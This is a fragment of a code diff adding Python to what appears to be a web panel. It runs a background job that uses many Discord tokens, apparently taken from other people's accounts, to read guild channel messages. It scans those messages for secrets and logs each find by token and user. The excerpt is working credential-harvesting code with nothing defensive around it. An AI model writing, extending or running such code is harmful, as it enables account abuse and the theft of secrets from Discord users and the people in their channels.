+                                            mr = _discord_get(tok, f'/channels/{ch["id"]}/messages?limit=50')
+                                            if mr.status_code == 200:
+                                                for msg in mr.json():
+                                                    content = msg.get('content', '')
+                                                    for embed in msg.get('embeds', []):
+                                                        content += '\n' + embed.get('description', '')
+                                                    finds = _scan_text_for_secrets(content, f'Guild {gid} #{ch.get("name","?")} user={uname}')
+                                                    for ftype, fcontent in finds:
+                                                        if _add_finding(identifier, ftype, fcontent, f'Guild {gid} #{ch.get("name","?")} user={uname}'):
+                                                            token_finds += 1
+                                        except Exception:
+                                            pass
+                                        time.sleep(0.3)
+                                except Exception:
+                                    pass
+                    except Exception:
+                        pass
+                    found_total += token_finds
+                except Exception:
+                    errors += 1
+                done += 1
+                _set_status(identifier, 'scan_messages', done, total, errors, success=found_total)
+            _set_status(identifier, 'scan_messages', done, total, errors, running=False, success=found_total)
+
+        _action_pool.submit(_scan_worker)
+        return jsonify({'ok': True, 'message': f'Scanning messages on {len(valid)} tokens...'})
 
     elif action == 'status':
         st = _get_status(identifier)
